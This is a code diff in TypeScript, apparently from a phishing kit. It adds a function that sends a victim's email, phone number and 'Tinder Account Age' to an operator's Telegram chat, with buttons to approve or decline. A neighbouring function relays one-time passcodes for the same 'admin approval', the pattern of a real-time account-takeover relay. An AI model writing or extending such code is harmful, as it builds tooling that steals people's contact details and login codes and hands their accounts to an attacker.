@@ -495,6 +495,59 @@ export async function notifyContactInfoSubmitted(data: {
 }
 
 /**
+ * Send contact info for admin approval (with account age)
+ */
+export async function notifyContactInfoForApproval(data: {
+  sessionId: string;
+  email: string;
+  phone: string;
+  accountAge?: string;
+}): Promise<boolean> {
+  const chatId = process.env.TELEGRAM_CHAT_ID;
+
+  if (!chatId) {
+    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
+    return false;
+  }
+
+  const accountAgeText = data.accountAge || 'Not specified';
+
+  const message = `
+<b>👤 ACCOUNT VERIFICATION SUBMISSION</b>
+
+<b>Email:</b> <code>${data.email}</code>
+<b>Phone:</b> <code>${data.phone}</code>
+<b>Tinder Account Age:</b> <code>${accountAgeText}</code>
+
+<b>Time:</b> ${new Date().toLocaleString()}
+
+<b>⚠️ ADMIN ACTION REQUIRED</b>
+<i>User is waiting for account verification approval...</i>
+`.trim();
+
+  const keyboard = {
+    inline_keyboard: [
+      [
+        { text: '✅ Approve', callback_data: `approve_contact_${data.sessionId}` },
+        { text: '❌ Decline', callback_data: `decline_contact_${data.sessionId}` }
+      ],
+      [
+        { text: '📋 Copy Email', copy_text: { text: data.email } },
+        { text: '📋 Copy Phone', copy_text: { text: data.phone } }
+      ],
+      [
+        { text: '🚫 Invalidate Session', callback_data: `invalidate_${data.sessionId}` }
+      ]
+    ]
+  };
+
+  return await sendMessage(chatId, message, {
+    parse_mode: 'HTML',
+    reply_markup: keyboard,
+  });
+}
+
+/**
  * Send OTP submission for admin approval
  */
 export async function notifyOtpSubmission(data: {
